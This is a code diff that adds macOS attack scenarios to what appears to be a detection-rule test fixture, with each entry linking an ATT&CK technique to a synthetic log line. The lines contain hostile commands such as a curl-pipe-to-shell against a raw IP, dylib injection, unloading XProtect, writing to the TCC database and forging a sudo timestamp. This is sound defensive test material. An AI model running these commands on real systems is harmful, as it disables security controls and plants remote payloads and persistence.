@@ -1501,4 +1501,18 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1547.001", desc: "Script dropped into the all-users Startup folder", line: "<134>Aug 31 06:10:07 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\wscript.exe TargetFilename: C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\run.vbs" },
   { technique: "T1137.006", desc: "XLL add-in dropped into Excel's XLSTART directory", line: "<134>Aug 31 06:10:08 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\cmd.exe TargetFilename: C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Excel\\XLSTART\\evil.xll" },
   { technique: "T1137.006", desc: "Office add-in registered against a manifest in a user profile", line: "<134>Aug 31 06:10:09 win11 sysmon: RegistryEvent (Value Set) TargetObject: HKCU\\Software\\Microsoft\\Office\\16.0\\Excel\\Addins\\Updater\\Manifest Details: C:\\Users\\bob\\AppData\\Roaming\\a.vsto" },
+
+  // ── 2.1200.0 — the macOS family ───────────────────────────────────────
+  // A duplicate pair, and two rules whose NAMES described something their
+  // patterns never looked at.
+  { technique: "T1543.001", desc: "LaunchAgent plist created by curl in a user Library", line: "<134>Aug 31 07:10:01 mac01 endpointsecurity: ES_EVENT_TYPE_NOTIFY_CREATE path=/Users/bob/Library/LaunchAgents/com.updater.helper.plist process=/usr/bin/curl" },
+  { technique: "T1543.001", desc: "LaunchDaemon plist created by a shell as root", line: "<134>Aug 31 07:10:02 mac01 auditd: file created /Library/LaunchDaemons/com.evil.daemon.plist by /bin/bash uid=0" },
+  { technique: "T1569.001", desc: "launchctl submit handing a shell a command directly", line: "<134>Aug 31 07:10:03 mac01 shell: launchctl submit -l updater -- /bin/sh -c 'curl http://45.9.148.99/p | sh'" },
+  { technique: "T1569.001", desc: "launchctl loading a plist staged in /tmp", line: "<134>Aug 31 07:10:04 mac01 shell: launchctl load -w /tmp/com.evil.agent.plist" },
+  { technique: "T1574.006", desc: "DYLD_INSERT_LIBRARIES pointing at a dylib in a shared directory", line: "<134>Aug 31 07:10:05 mac01 shell: DYLD_INSERT_LIBRARIES=/Users/Shared/inject.dylib /Applications/Safari.app/Contents/MacOS/Safari" },
+  { technique: "T1574.006", desc: "install_name_tool repointing a linked dylib", line: "<134>Aug 31 07:10:06 mac01 shell: install_name_tool -change /usr/lib/libz.dylib @executable_path/evil.dylib /Applications/App.app/Contents/MacOS/App" },
+  { technique: "T1547.015", desc: "osascript adding a hidden login item", line: "<134>Aug 31 07:10:07 mac01 shell: osascript -e 'tell application \"System Events\" to make new login item with properties {path:\"/Users/Shared/x.app\", hidden:true}'" },
+  { technique: "T1562.001", desc: "XProtect scan daemon unloaded", line: "<134>Aug 31 07:10:08 mac01 shell: launchctl unload -w /Library/Apple/System/Library/LaunchDaemons/com.apple.XProtect.daemon.scan.plist" },
+  { technique: "T1562.001", desc: "TCC database written directly with sqlite, bypassing the privacy UI", line: "<134>Aug 31 07:10:09 mac01 shell: sqlite3 /Library/Application Support/com.apple.TCC/TCC.db \"INSERT INTO access VALUES('kTCCServiceScreenCapture','com.evil',0,2,4,1)\"" },
+  { technique: "T1548.003", desc: "sudo timestamp file forged with touch", line: "<134>Aug 31 07:10:10 mac01 shell: touch /var/db/sudo/bob" },
 ];
